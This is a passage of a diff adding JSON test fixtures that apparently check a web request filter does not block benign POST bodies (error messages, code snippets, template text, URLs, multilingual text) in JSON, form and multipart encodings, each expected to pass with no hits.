+      },
+      "body": "{\"message\": \"I read 'Dune' and 'Emma' last week & loved both. 50% off or 2 for 1?\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#7",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"I read 'Dune' and 'Emma' last week & loved both. 50% off or 2 for 1?\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#8",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nI read 'Dune' and 'Emma' last week & loved both. 50% off or 2 for 1?\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#9",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=The+export+fails%3A+Error%3A+Cannot+find+module+%27..%2F..%2Futils%27+at+%2Fsrv%2Fapp%2Findex.js%3A12+%28id%3D5%29"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#10",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"The export fails: Error: Cannot find module '../../utils' at /srv/app/index.js:12 (id=5)\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#11",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"The export fails: Error: Cannot find module '../../utils' at /srv/app/index.js:12 (id=5)\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#12",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nThe export fails: Error: Cannot find module '../../utils' at /srv/app/index.js:12 (id=5)\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#13",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=I+ran+this+and+it+hangs%3A%0D%0A%0D%0Acurl+https%3A%2F%2Fapi.example.com%2Fv1%2Fitems%0D%0Als+-la%0D%0A%0D%0AWhat+now%3F"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#14",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"I ran this and it hangs:\\r\\n\\r\\ncurl https://api.example.com/v1/items\\r\\nls -la\\r\\n\\r\\nWhat now?\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#15",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"I ran this and it hangs:\\r\\n\\r\\ncurl https://api.example.com/v1/items\\r\\nls -la\\r\\n\\r\\nWhat now?\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#16",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nI ran this and it hangs:\r\n\r\ncurl https://api.example.com/v1/items\r\nls -la\r\n\r\nWhat now?\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#17",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=Could+not+select+a+delivery+date+from+the+list%3B+the+union+of+both+calendars+is+empty."
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#18",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Could not select a delivery date from the list; the union of both calendars is empty.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#19",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Could not select a delivery date from the list; the union of both calendars is empty.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#20",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nCould not select a delivery date from the list; the union of both calendars is empty.\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#21",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=You+have+an+error+in+your+SQL+syntax%3B+check+the+manual+near+%27WHERE+id+%3D+5%27+at+line+1"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#22",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"You have an error in your SQL syntax; check the manual near 'WHERE id = 5' at line 1\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#23",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"You have an error in your SQL syntax; check the manual near 'WHERE id = 5' at line 1\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#24",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nYou have an error in your SQL syntax; check the manual near 'WHERE id = 5' at line 1\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#25",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=Traceback+%28most+recent+call+last%29%3A%0A++File+%22%2Fapp%2Fmain.py%22%2C+line+10%2C+in+%3Cmodule%3E%0AKeyError%3A+%27id%27"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#26",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Traceback (most recent call last):\\n  File \\\"/app/main.py\\\", line 10, in <module>\\nKeyError: 'id'\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#27",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Traceback (most recent call last):\\n  File \\\"/app/main.py\\\", line 10, in <module>\\nKeyError: 'id'\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#28",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nTraceback (most recent call last):\n  File \"/app/main.py\", line 10, in <module>\nKeyError: 'id'\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#29",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=How+do+I+use+%3Cscript%3E+tags+in+the+header%3F+My+theme+has+no+field+for+it."
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#30",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"How do I use <script> tags in the header? My theme has no field for it.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#31",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"How do I use <script> tags in the header? My theme has no field for it.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#32",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nHow do I use <script> tags in the header? My theme has no field for it.\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#33",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=Dear+%7B%7Bfirst_name%7D%7D%2C+your+appointment+is+on+%7B%7B+date+%7D%7D."
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#34",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Dear {{first_name}}, your appointment is on {{ date }}.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#35",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"Dear {{first_name}}, your appointment is on {{ date }}.\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#36",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nDear {{first_name}}, your appointment is on {{ date }}.\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#37",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=https%3A%2F%2Fexample.com%2Fwatch%3Fv%3DdQw4w9WgXcQ%26list%3DPL1%26index%3D2+%7C+see+from+1%3A20%3B+or+later"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#38",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"https://example.com/watch?v=dQw4w9WgXcQ&list=PL1&index=2 | see from 1:20; or later\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#39",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/json"
+      },
+      "body": "{\"message\": \"https://example.com/watch?v=dQw4w9WgXcQ&list=PL1&index=2 | see from 1:20; or later\"}"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#40",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "multipart/form-data; boundary=----b7"
+      },
+      "body": "------b7\r\nContent-Disposition: form-data; name=\"message\"\r\n\r\nhttps://example.com/watch?v=dQw4w9WgXcQ&list=PL1&index=2 | see from 1:20; or later\r\n------b7--\r\n"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#41",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
+      "ip": "203.0.113.240",
+      "method": "POST",
+      "path": "/account",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+       "Accept": "text/html",
+       "Accept-Language": "en-US,en;q=0.9",
+       "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "subject=Help&message=%E4%BD%A0%E5%A5%BD%EF%BC%8C%E6%88%91%E7%9A%84%E8%AE%A2%E5%8D%95%E6%B2%A1%E6%9C%89%E5%88%B0%E3%80%82+Prix+%3A+12%2C50+%E2%82%AC%3B+d%C3%A9j%C3%A0+pay%C3%A9+%F0%9F%98%80"
+     },
+     "expect": {
+      "action": "pass",
+      "hits": [],
+      "score": 0
+     }
+    }
+   ]
+  },
+  {
+   "id": "WhatPeoplePost/test_they_pass_in_every_kind_of_body#42",
+   "config": {
+    "mode": "enforce",
+    "inspect_body": true
+   },
+   "steps": [
+    {
+     "at": 0,
+     "request": {
